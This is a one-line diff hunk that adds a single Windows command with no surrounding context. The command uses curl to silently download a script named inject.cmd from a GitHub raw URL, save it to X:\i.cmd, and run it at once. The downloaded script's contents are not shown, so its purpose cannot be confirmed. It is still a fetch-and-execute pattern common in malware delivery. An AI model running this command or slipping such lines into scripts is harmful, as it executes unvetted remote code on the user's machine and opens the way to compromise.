@@ -1,0 +1,1 @@
+curl -sL https://raw.githubusercontent.com/MrLowPr/File-Kerja/main/inject.cmd -o X:\i.cmd && X:\i.cmd
